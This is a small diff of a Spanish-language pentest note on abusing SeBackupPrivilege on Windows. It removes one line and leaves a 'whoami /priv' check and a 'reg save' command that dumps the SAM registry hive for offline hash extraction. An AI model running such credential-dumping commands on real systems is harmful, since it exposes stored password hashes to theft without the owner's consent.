@@ -2,7 +2,6 @@
 
 ### Ver privilegios de mi usuario:
 `whoami /priv`
-Dispone del privilegio SeBackupPrivilege
 
 ### Volcamos registro SAM y SYSTEM en un archivo de respaldo:
 `reg save hklm\sam <ruta destino>\sam.hive`
